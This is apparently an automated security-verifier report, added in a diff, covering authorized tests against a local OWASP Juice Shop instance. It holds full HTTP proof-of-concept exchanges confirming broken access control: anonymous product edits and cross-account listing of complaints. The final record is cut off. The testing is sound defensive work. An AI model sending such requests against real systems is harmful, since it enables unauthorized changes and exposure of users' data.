@@ -1,0 +1,1488 @@
+meta:
+  schema_version: 1
+  generated: '2026-12-22T10:25:59.467048Z'
+  verifier_version: 0.1.0a1 (2123536c, 2026-12-22)
+  model: claude-sonnet-5
+  profile: claude
+  model_effort: low
+  model_calls: 30
+  source_assessment: /home/runner/work/appsec-analyzer-test/appsec-analyzer-test/results/juice-shop/standard/20261222-054836_dev_dfc2caa8/appsec-assessment-juice-shop-standard.yaml
+  source_assessment_sha256: 494dc66073eac69a22f40cc3b01b6a5a07e3472c615416925845d5ac7c332a8b
+  target:
+    base_url: http://127.0.0.1:32768
+    environment: local
+    reachable: null
+    detected_build: null
+    build_match: unknown
+  scope:
+    file: /home/runner/work/appsec-analyzer-test/appsec-analyzer-test/.work/runs/juice-shop/standard/20261222-102529/verification/scope.yaml
+    sha256: 03fe1af300395420bb7734c2c756320e7766600d1d641be6f70091277c428718
+    owner: appsec-analyzer-test suite
+    window_from: '2026-12-22T10:20:51Z'
+    window_until: '2026-12-22T22:25:51Z'
+  authorization:
+    confirmed: true
+    mode: ci-flag
+    at: '2026-12-22T10:25:53.283319Z'
+  limits:
+    max_requests: 2000
+    max_attempts: 12
+    max_calls: 500
+    max_duration_s: 480.0
+    rate_rps: 5
+    cost_limit_usd: 30.0
+  identities:
+  - role: account-1
+    authenticated: true
+  - role: account-2
+    authenticated: true
+  - role: admin-1
+    authenticated: true
+  summary:
+    confirmed: 3
+    shown_without_exploit: 0
+    not_reproducible: 0
+    blocked: 0
+    inconclusive: 0
+    not_attempted: 2
+    total: 5
+  safety:
+    mode: intrusive
+    read_only: false
+    access_restrictions_assumed: true
+    destructive_actions: forbidden
+    state_changes_cleaned: false
+  contacted_target: true
+  interrupted: false
+  earlier_hints: true
+  model_phases:
+    Test agent:
+      calls: 16
+      seconds: 112.59499999999997
+      usd: 0.3442058
+    Technical QA:
+      calls: 3
+      seconds: 22.351
+      usd: 0.136572
+    Presentation:
+      calls: 6
+      seconds: 66.122
+      usd: 0.2137144
+    Evidence QA:
+      calls: 3
+      seconds: 7.036999999999999
+      usd: 0.11146600000000001
+  api_prices: true
+  show_costs: true
+results:
+- result_id: VF-001
+  finding_ref:
+    id: T-066
+    match_key: server.ts|CWE-862
+    instance: server.ts:400
+    title: Product update route lacks authentication
+    cwe: CWE-862
+    variant: variant-001
+    variant_digest: 160be8be6e83c01acac30a7cfd48fe09beb84dfd09928bdb4c4bbe1f58385748
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: confirmed
+  confidence: medium
+  rationale: Unauthenticated PUT /api/Products/57 (no role) succeeded and changed
+    the owner's product description to second_marker, as confirmed by the owner's
+    subsequent GET returning the updated value. This shows PUT /api/Products/:id lacks
+    any authentication/authorization check, allowing arbitrary unauthenticated modification
+    of any product record.
+  proof:
+    marker: vrf91935c87e744d821
+    second_marker: vrf91935c87d398f6fa
+    checked: true
+    contract: 3
+    steps:
+    - 2
+    - 3
+    - 4
+    - 5
+    kind: access-control
+    form: record-change
+    tested_path: /api/Products/:id
+    variant: variant-001
+    hypothesis: PUT /api/Products/:id lacks auth; an unauthenticated caller can change
+      a product created by account-1.
+    observation_pointer: null
+    scope: cited requests only, on a resource account-1 created and a request without
+      a login wrote to; the record with the markers stays on the target
+    access_restriction:
+      source: assumed by the Verifier for finding T-066; no rule was declared for
+        the request
+      restriction: The request requires a signed-in account.
+      assumed: true
+      path: /api/Products/:id
+      method: PUT
+      allowed_roles:
+      - account-1
+      denied_roles:
+      - anonymous
+  identities_used:
+  - account-1
+  - anonymous
+  state_changes: []
+  deviation: null
+  observations:
+  - 'Application screenshot unavailable: no application page showing the confirmed
+    effect was captured; for API-only findings the recorded HTTP exchanges are the
+    primary evidence.'
+  - 'Deviation: the owner created its own test resource with POST /api/Products, a
+    route the assessment names for this resource outside this finding (VER-043).'
+  limits_hit: null
+  evidence:
+  - kind: exchange
+    path: evidence/T-066-160be8be6e83c01a-exchanges.json
+    redacted: true
+    sha256: e9b34d33511ab5f28d2d17305c92024e3869e9737ef503524be73dc231273f7f
+  - kind: har
+    path: evidence/T-066-160be8be6e83c01a-poc.har
+    redacted: true
+    sha256: 094ddc952e6cf2152b1be61d7a7f30427f9bee594308fa9625825490b02771b3
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-066-160be8be6e83c01a-product-update-route-lacks-authentication-http-1.png
+    sha256: 57ef9bc25efdbfa5131af57ab7e19678118b508ebc9191900e80934396496574
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 1
+    composed_by: verifier
+    overview: true
+  - kind: screenshot
+    path: evidence/T-066-160be8be6e83c01a-product-update-route-lacks-authentication-http-2.png
+    sha256: 8f479191faeb5b46685f137ffe6033bf950bf768e4bccad0c8d57c5697a1e4d9
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 3
+    composed_by: test-agent
+    reviewable: true
+  poc:
+    file: evidence/T-066-160be8be6e83c01a-poc.har
+    steps:
+    - step: 2
+      line: http_request POST http://127.0.0.1:32768/api/Products as account-1 → 201,
+        267 bytes
+      decisive: true
+    - step: 3
+      line: http_request GET http://127.0.0.1:32768/api/Products/57 as account-1 →
+        200, 267 bytes
+      decisive: true
+    - step: 4
+      line: http_request PUT http://127.0.0.1:32768/api/Products/57 as anonymous →
+        200, 267 bytes
+      decisive: true
+    - step: 5
+      line: http_request GET http://127.0.0.1:32768/api/Products/57 as account-1 →
+        200, 267 bytes
+      decisive: true
+    shown:
+    - step: 2
+      request: 'POST /api/Products HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 81
+
+        content-type: application/json
+
+
+        {"name":"test-product-vrf91935c87","description":"vrf91935c87e744d821","price":1}'
+      elapsed_ms: 95
+      response: 'HTTP/1.1 201 Created
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        location: /api/Products/57
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 267
+
+        etag: W/"10b-B1gz6hlaAL5BAp5Hb3n8YA/n/TU"
+
+        vary: Accept-Encoding
+
+        date: Tue, 22 Dec 2026 10:26:15 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":{"id":57,"name":"test-product-vrf91935c87","description":"vrf91935c87e744d821","price":1,"updatedAt":"2026-12-22T10:26:15.696Z","createdAt":"2026-12-22T10:26:15.696Z","deluxePrice":null,"image":null,"alternateImages":null,"deletedAt":null}}'
+      role: normal
+      role_label: Owner (account-1) creates a test product
+      request_excerpt: 'POST /api/Products HTTP/1.1
+
+
+        {"name":"test-product-vrf91935c87","description":"vrf91935c87e744d821","price":1}'
+      response_excerpt: 'HTTP/1.1 201 Created
+
+        location: /api/Products/57
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":{"id":57,"name":"test-product-vrf91935c87","description":"vrf91935c87e744d821","price":1,"updatedAt":"2026-12-22T10:26:15.696Z","createdAt":"2026-12-22T10:26:15.696Z","deluxePrice":null,"image":null,"alternateImages":null,"deletedAt":null}}'
+      facts: []
+    - step: 3
+      request: 'GET /api/Products/57 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 18
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 267
+
+        etag: W/"10b-vIcbhqDtd04fNfyzP/QL4SHLb9Y"
+
+        vary: Accept-Encoding
+
+        date: Tue, 22 Dec 2026 10:26:23 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":{"id":57,"name":"test-product-vrf91935c87","description":"vrf91935c87e744d821","price":1,"deluxePrice":null,"image":null,"alternateImages":null,"createdAt":"2026-12-22T10:26:15.696Z","updatedAt":"2026-12-22T10:26:15.696Z","deletedAt":null}}'
+      role: normal
+      role_label: Owner reads back the product, confirming initial marker
+      request_excerpt: GET /api/Products/57 HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":{"id":57,"name":"test-product-vrf91935c87","description":"vrf91935c87e744d821","price":1,"deluxePrice":null,"image":null,"alternateImages":null,"createdAt":"2026-12-22T10:26:15.696Z","updatedAt":"2026-12-22T10:26:15.696Z","deletedAt":null}}'
+      facts: []
+    - step: 4
+      request: 'PUT /api/Products/57 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        content-length: 37
+
+        content-type: application/json
+
+
+        {"description":"vrf91935c87d398f6fa"}'
+      elapsed_ms: 16
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 267
+
+        etag: W/"10b-EaG80fu+ky+YJLf393xpnGuHT1A"
+
+        vary: Accept-Encoding
+
+        date: Tue, 22 Dec 2026 10:26:27 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":{"id":57,"name":"test-product-vrf91935c87","description":"vrf91935c87d398f6fa","price":1,"deluxePrice":null,"image":null,"alternateImages":null,"createdAt":"2026-12-22T10:26:15.696Z","updatedAt":"2026-12-22T10:26:27.124Z","deletedAt":null}}'
+      role: attack
+      role_label: Unauthenticated PUT changes the product's description
+      request_excerpt: '⟦PUT /api/Products/57⟧ HTTP/1.1
+
+
+        {"description":"vrf91935c87d398f6fa"}'
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":{"id":57,"name":"test-product-vrf91935c87",⟦"description":"vrf91935c87d398f6fa"⟧,"price":1,"deluxePrice":null,"image":null,"alternateImages":null,"createdAt":"2026-12-22T10:26:15.696Z","updatedAt":"2026-12-22T10:26:27.124Z","deletedAt":null}}'
+      facts:
+      - '⟦PUT /api/Products/57⟧: no authentication header or cookie sent'
+      - '⟦"description":"vrf91935c87d398f6fa"⟧: attacker''s new value accepted'
+    - step: 5
+      request: 'GET /api/Products/57 HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 15
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 267
+
+        etag: W/"10b-EaG80fu+ky+YJLf393xpnGuHT1A"
+
+        vary: Accept-Encoding
+
+        date: Tue, 22 Dec 2026 10:26:31 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":{"id":57,"name":"test-product-vrf91935c87","description":"vrf91935c87d398f6fa","price":1,"deluxePrice":null,"image":null,"alternateImages":null,"createdAt":"2026-12-22T10:26:15.696Z","updatedAt":"2026-12-22T10:26:27.124Z","deletedAt":null}}'
+      role: outcome
+      role_label: Owner's follow-up read shows the attacker's change persisted
+      request_excerpt: GET /api/Products/57 HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":{"id":57,"name":"test-product-vrf91935c87",⟦"description":"vrf91935c87d398f6fa"⟧,"price":1,"deluxePrice":null,"image":null,"alternateImages":null,"createdAt":"2026-12-22T10:26:15.696Z","updatedAt":"2026-12-22T10:26:27.124Z","deletedAt":null}}'
+      facts:
+      - '⟦"description":"vrf91935c87d398f6fa"⟧: change persisted when owner reads
+        it back'
+    presentation:
+      composed_by: test-agent
+      summary: An unauthenticated PUT request to /api/Products/57 changed the product's
+        description to an attacker-chosen value, and the owner's own read afterward
+        confirmed the change took effect — proving the update route requires no login.
+    why:
+      lead: Missing authorization, because a request without login changed the record
+        that account-1 created.
+      checks:
+      - ok: true
+        name: Access shown
+        text: without login got the answer (step 4).
+      - ok: true
+        name: Rule
+        text: 'The request requires a signed-in account. Source: assumed by the Verifier
+          for finding T-066; no rule was declared for the request.'
+      closing: 'Confirmed: the access violates the rule.'
+  planning:
+  - step: 1
+    path: /api/Products/:id
+    hypothesis: PUT /api/Products/:id lacks auth; an unauthenticated caller can change
+      a product created by account-1.
+  evidence_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    visual_review: performed
+    images_reviewed:
+    - evidence/T-066-160be8be6e83c01a-product-update-route-lacks-authentication-http-2.png
+    reason: Evidence text and layout checks passed; 1 screenshot reviewed.
+    issues: []
+    presentations: []
+    variants:
+    - T-066-160be8be6e83c01a
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 2
+      status: observed
+      review: 1
+      summary: account-1 created product 57 with marker description, establishing
+        ownership.
+    - step: 4
+      status: observed
+      review: 1
+      summary: Unauthenticated PUT to /api/Products/57 succeeded (200) and changed
+        description to second_marker.
+    - step: 5
+      status: observed
+      review: 1
+      summary: Owner's subsequent GET confirms the persisted change, proving the anonymous
+        write took effect and was not merely echoed.
+  selection_reason: null
+  target_location:
+    source_file: server.ts
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-22T10:25:59.468200Z'
+    finished: '2026-12-22T10:27:16.032059Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-002
+  finding_ref:
+    id: T-114
+    match_key: server.ts|CWE-862
+    instance: server.ts:411
+    title: Any authenticated user can list all complaints — server.ts:411
+    cwe: CWE-862
+    variant: null
+    variant_digest: null
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: confirmed
+  confidence: medium
+  rationale: POST created a complaint with marker as account-1 (no UserId filter,
+    appended as null). GET /api/Complaints as account-1 returned both the system complaint
+    (UserId 3) and the marker complaint. Unauthenticated GET was rejected (401), establishing
+    the route requires sign-in. GET as account-2, a different normal account, returned
+    the identical full list including account-1's marker complaint and the other user's
+    (UserId 3) complaint - proving the endpoint is not filtered per-caller and any
+    authenticated user can list all complaints.
+  proof:
+    marker: vrfaf062ca8f55175e4
+    checked: true
+    contract: 3
+    steps:
+    - 4
+    - 5
+    - 6
+    - 7
+    kind: access-control
+    form: record-marker
+    tested_path: /api/Complaints
+    variant: null
+    hypothesis: A normal account's complaint should only be visible to that account;
+      GET /api/Complaints returns all complaints instead of filtering by UserId.
+    observation_pointer: null
+    scope: cited requests only, on a resource account-1 created; the record with the
+      marker stays on the target
+    access_restriction:
+      source: assumed by the Verifier for finding T-114; no rule was declared for
+        the request
+      restriction: Only the account that owns the record may read or change it.
+      assumed: true
+      path: /api/Complaints
+      method: GET
+      allowed_roles:
+      - account-1
+      denied_roles:
+      - account-2
+  identities_used:
+  - account-1
+  - account-2
+  - anonymous
+  state_changes: []
+  deviation: null
+  observations:
+  - Complaint UserId was null on creation rather than the creator's id, consistent
+    with the missing appendUserId-style filtering noted in the finding.
+  - 'Application screenshot unavailable: no application page showing the confirmed
+    effect was captured; for API-only findings the recorded HTTP exchanges are the
+    primary evidence.'
+  - 'Own test record: created with POST /api/Complaints, declared in server.ts, a
+    request outside this finding''s file (VER-008).'
+  - 'Derived request: POST /api/Complaints, resolved from the source for the write
+    the agent sends or names. Reason: server.ts:412 declares it; derived by the Verifier
+    for the write the agent sends or names (VER-008)'
+  limits_hit: null
+  evidence:
+  - kind: exchange
+    path: evidence/T-114-exchanges.json
+    redacted: true
+    sha256: ca34ee3d39566cb171c95a16561796cb08c2e479a57e0f0d437a4de048552771
+  - kind: har
+    path: evidence/T-114-poc.har
+    redacted: true
+    sha256: 5e912e3757a48b645532b40d46f1e5f270b0ef89acef05a2da4881ad1b9955a4
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-114-any-authenticated-user-can-list-all-complaints-http-1.png
+    sha256: 3da3555f7c2cb2b2a92b27ded9b2eb93176d24757287ebe4fe2d1753f7e3fa74
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 1
+    composed_by: verifier
+    overview: true
+  - kind: screenshot
+    path: evidence/T-114-any-authenticated-user-can-list-all-complaints-http-2.png
+    sha256: 3633c2236239c1031189b3b308a80b522eb43c77b989e0673dedeeac13b4c2b3
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 2
+    composed_by: test-agent
+    reviewable: true
+  poc:
+    file: evidence/T-114-poc.har
+    steps:
+    - step: 4
+      line: http_request POST http://127.0.0.1:32768/api/Complaints as account-1 →
+        201, 172 bytes
+      decisive: true
+    - step: 5
+      line: http_request GET http://127.0.0.1:32768/api/Complaints as account-1 →
+        200, 364 bytes
+      decisive: true
+    - step: 6
+      line: http_request GET http://127.0.0.1:32768/api/Complaints as anonymous →
+        401, 972 bytes
+      decisive: true
+    - step: 7
+      line: http_request GET http://127.0.0.1:32768/api/Complaints as account-2 →
+        200, 364 bytes
+      decisive: true
+    shown:
+    - step: 4
+      request: 'POST /api/Complaints HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+        content-length: 48
+
+        content-type: application/json
+
+
+        {"message":"vrfaf062ca8f55175e4","customerId":1}'
+      elapsed_ms: 20
+      response: 'HTTP/1.1 201 Created
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        location: /api/Complaints/2
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 172
+
+        etag: W/"ac-pQM941EErcMU99z2shMeu5Mby+g"
+
+        vary: Accept-Encoding
+
+        date: Tue, 22 Dec 2026 10:27:51 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":{"id":2,"message":"vrfaf062ca8f55175e4","updatedAt":"2026-12-22T10:27:51.268Z","createdAt":"2026-12-22T10:27:51.268Z","UserId":null,"file":null}}'
+      role: normal
+      role_label: account-1 creates a complaint containing the marker
+      request_excerpt: 'POST /api/Complaints HTTP/1.1
+
+
+        {"message":"vrfaf062ca8f55175e4","customerId":1}'
+      response_excerpt: 'HTTP/1.1 201 Created
+
+        location: /api/Complaints/2
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":{"id":2,"message":"vrfaf062ca8f55175e4","updatedAt":"2026-12-22T10:27:51.268Z","createdAt":"2026-12-22T10:27:51.268Z","UserId":null,"file":null}}'
+      facts: []
+    - step: 5
+      request: 'GET /api/Complaints HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 14
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 364
+
+        etag: W/"16c-ScLN+vznXo25qiI4tM+/NzuVHE4"
+
+        vary: Accept-Encoding
+
+        date: Tue, 22 Dec 2026 10:27:58 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":[{"UserId":3,"id":1,"message":"I''ll build my own
+        eCommerce business! With Black Jack! And Hookers!","file":null,"createdAt":"2026-12-22T10:25:49.958Z","updatedAt":"2026-12-22T10:25:49.958Z"},{"UserId":null,"id":2,"message":"vrfaf062ca8f55175e4","file":null,"createdAt":"2026-12-22T10:27:51.268Z","updatedAt":"2026-12-22T10:27:51.268Z"}]}'
+      role: normal
+      role_label: account-1 reads the complaints list, sees its own and another user's
+        complaint
+      request_excerpt: GET /api/Complaints HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":[{"UserId":3,"id":1,"message":"I''ll build my own
+        eCommerce business! With Black Jack! And Hookers!","file":null,"createdAt":"2026-12-22T10:25:49.958Z","updatedAt":"2026-12-22T10:25:49.958Z"},{"UserId":null,"id":2,"message":"vrfaf062ca8f55175e4","file":null,"createdAt":"2026-12-22T10:27:51.268Z","updatedAt":"2026-12-22T10:27:51.268Z"}]}'
+      facts: []
+    - step: 6
+      request: 'GET /api/Complaints HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 2
+      response: "HTTP/1.1 401 Unauthorized\naccess-control-allow-origin: *\nx-content-type-options:\
+        \ nosniff\nx-frame-options: SAMEORIGIN\npermissions-policy: payment=(self)\n\
+        x-recruiting: /#/jobs\ncontent-type: text/html; charset=utf-8\nvary: Accept-Encoding\n\
+        date: Tue, 22 Dec 2026 10:28:02 GMT\nconnection: keep-alive\nkeep-alive: timeout=5\n\
+        transfer-encoding: chunked\n\n<html>\n  <head>\n    <meta charset='utf-8'>\
+        \ \n    <title>UnauthorizedError: No Authorization header was found</title>\n\
+        \    <style>* {\n  margin: 0;\n  padding: 0;\n  outline: 0;\n}\n\nbody {\n\
+        \  padding: 80px 100px;\n  font: 13px \"Helvetica Neue\", \"Lucida Grande\"\
+        , \"Arial\";\n  background: #ECE9E9 -webkit-gradient(linear, 0% 0%, 0% 100%,\
+        \ from(#fff), to(#ECE9E9));\n  background: #ECE9E9 -moz-linear-gradient(top,\
+        \ #fff, #ECE9E9);\n  background-repeat: no-repeat;\n  color: #555;\n  -webkit-font-smoothing:\
+        \ antialiased;\n}\nh1, h2 {\n  font-size: 22px;\n  color: #343434;\n}\nh1\
+        \ em, h2 em {\n  padding: 0 5px;\n  font-weight: normal;\n}\nh1 {\n  font-size:\
+        \ 60px;\n}\nh2 {\n  margin-top: 10px;\n}\nul li {\n  list-style: none;\n}\n\
+        #stacktrace {\n  margin-left: 60px;\n}\n</style>\n  </head>\n  <body>\n  \
+        \  <div id=\"wrapper\">\n      <h1>OWASP Juice Shop (Express ^4.22.1)</h1>\n\
+        \      <h2><em>401</em> UnauthorizedError: No Authorization header was found</h2>\n\
+        \      <ul id=\"stacktrace\"></ul>\n    </div>\n  </body>\n</html>\n"
+      role: control
+      role_label: same request without any credentials is rejected
+      request_excerpt: GET /api/Complaints HTTP/1.1
+      response_excerpt: 'HTTP/1.1 401 Unauthorized
+
+        content-type: text/html; charset=utf-8
+
+
+        UnauthorizedError: No Authorization header was found'
+      facts: []
+    - step: 7
+      request: 'GET /api/Complaints HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-2]
+
+        cookie: [identity account-2]
+
+
+        '
+      elapsed_ms: 18
+      response: 'HTTP/1.1 200 OK
+
+        access-control-allow-origin: *
+
+        x-content-type-options: nosniff
+
+        x-frame-options: SAMEORIGIN
+
+        permissions-policy: payment=(self)
+
+        x-recruiting: /#/jobs
+
+        content-type: application/json; charset=utf-8
+
+        content-length: 364
+
+        etag: W/"16c-ScLN+vznXo25qiI4tM+/NzuVHE4"
+
+        vary: Accept-Encoding
+
+        date: Tue, 22 Dec 2026 10:28:05 GMT
+
+        connection: keep-alive
+
+        keep-alive: timeout=5
+
+
+        {"status":"success","data":[{"UserId":3,"id":1,"message":"I''ll build my own
+        eCommerce business! With Black Jack! And Hookers!","file":null,"createdAt":"2026-12-22T10:25:49.958Z","updatedAt":"2026-12-22T10:25:49.958Z"},{"UserId":null,"id":2,"message":"vrfaf062ca8f55175e4","file":null,"createdAt":"2026-12-22T10:27:51.268Z","updatedAt":"2026-12-22T10:27:51.268Z"}]}'
+      role: attack
+      role_label: a different authenticated account (account-2) gets the identical
+        unfiltered list
+      request_excerpt: GET /api/Complaints HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json; charset=utf-8
+
+
+        {"status":"success","data":[{⟦"UserId":3,"id":1⟧,"message":"I''ll build my
+        own eCommerce business! With Black Jack! And Hookers!","file":null,"createdAt":"2026-12-22T10:25:49.958Z","updatedAt":"2026-12-22T10:25:49.958Z"},{"UserId":null,"id":2,"message":"⟦vrfaf062ca8f55175e4⟧","file":null,"createdAt":"2026-12-22T10:27:51.268Z","updatedAt":"2026-12-22T10:27:51.268Z"}]}'
+      facts:
+      - '⟦vrfaf062ca8f55175e4⟧: account-1''s complaint visible to account-2'
+      - '⟦"UserId":3,"id":1⟧: another user''s complaint also visible'
+    presentation:
+      composed_by: test-agent
+      summary: account-1 created a complaint marked vrfaf062ca8f55175e4. GET /api/Complaints
+        as account-1 returned it alongside another user's complaint (UserId 3). The
+        same GET without credentials was rejected (401), but account-2, a different
+        authenticated account, received the exact same unfiltered list including both
+        complaints, proving the endpoint does not filter by caller's UserId.
+    why:
+      lead: Missing authorization, because account-2 reads the record that account-1
+        created.
+      checks:
+      - ok: true
+        name: Access shown
+        text: account-2 got the answer of step 5, identical as compared in code (step
+          7).
+      - ok: true
+        name: Control
+        text: 'without login: 401 (step 6), so the resource is not open to everyone.'
+      - ok: true
+        name: Rule
+        text: 'Only the account that owns the record may read or change it. Source:
+          assumed by the Verifier for finding T-114; no rule was declared for the
+          request.'
+      closing: 'Confirmed: the access violates the rule.'
+  planning:
+  - step: 3
+    path: /api/Complaints
+    hypothesis: A normal account's complaint should only be visible to that account;
+      GET /api/Complaints returns all complaints instead of filtering by UserId.
+  evidence_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    visual_review: performed
+    images_reviewed:
+    - evidence/T-114-any-authenticated-user-can-list-all-complaints-http-2.png
+    reason: Evidence text and layout checks passed; 1 screenshot reviewed.
+    issues: []
+    presentations: []
+    variants:
+    - T-114
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 5
+      status: observed
+      review: 1
+      summary: account-1 GET returns its own marker complaint plus a pre-existing
+        complaint (UserId 3) belonging to another user, showing no per-caller filtering
+        even for the creating account.
+    - step: 7
+      status: observed
+      review: 1
+      summary: account-2, a different authenticated normal account, retrieves the
+        identical full list including account-1's marker complaint, confirming the
+        endpoint discloses other users' complaint records to any authenticated caller.
+    - step: 6
+      status: observed
+      review: 1
+      summary: Unauthenticated GET is rejected with 401, establishing the route does
+        require sign-in but performs no further per-user scoping beyond that.
+  selection_reason: null
+  target_location:
+    source_file: server.ts
+    source_line: null
+  request_sources:
+  - assessment
+  - verifier-derived
+  timing:
+    started: '2026-12-22T10:27:16.032220Z'
+    finished: '2026-12-22T10:28:48.251550Z'
+  readiness: ready
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-003
+  finding_ref:
+    id: T-137
+    match_key: routes/authenticatedusers.ts|CWE-862
+    instance: routes/authenticatedUsers.ts:12
+    title: Any authenticated user can list all accounts — routes/authenticatedUsers.ts:12
+    cwe: CWE-862
+    variant: variant-001
+    variant_digest: da945986f27c954e7f0b90a078a4235cf52cdd95277e6cc4cb4de781d1caa8b1
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: confirmed
+  confidence: medium
+  rationale: account-1, account-2, and admin-1 all receive identical 200 responses
+    (length 8953) from GET /rest/user/authentication-details, while unauthenticated
+    access is rejected with 401 and a random comparable path returns 500. This confirms
+    a normal low-privilege account gets the identical full response that the privileged
+    admin account gets, proving the endpoint lacks a role check and any authenticated
+    user can list all accounts.
+  proof:
+    checked: true
+    contract: 3
+    steps:
+    - 2
+    - 3
+    - 4
+    - 5
+    - 6
+    kind: access-control
+    form: privileged-comparison
+    tested_path: /rest/user/authentication-details
+    variant: variant-001
+    hypothesis: A normal authenticated account can access the authentication-details
+      endpoint and receive the same full user list as the admin, including other accounts'
+      data.
+    observation_pointer: null
+    scope: cited requests only; the access comparison and its expected restriction
+      are recorded separately
+    access_restriction:
+      source: assumed by the Verifier for finding T-137; no rule was declared for
+        the request
+      restriction: Only a privileged account may use the function.
+      assumed: true
+      path: /rest/user/authentication-details
+      method: GET
+      allowed_roles:
+      - admin-1
+      denied_roles:
+      - account-1
+      - account-2
+  identities_used:
+  - account-1
+  - account-2
+  - admin-1
+  - anonymous
+  state_changes: []
+  deviation: null
+  observations:
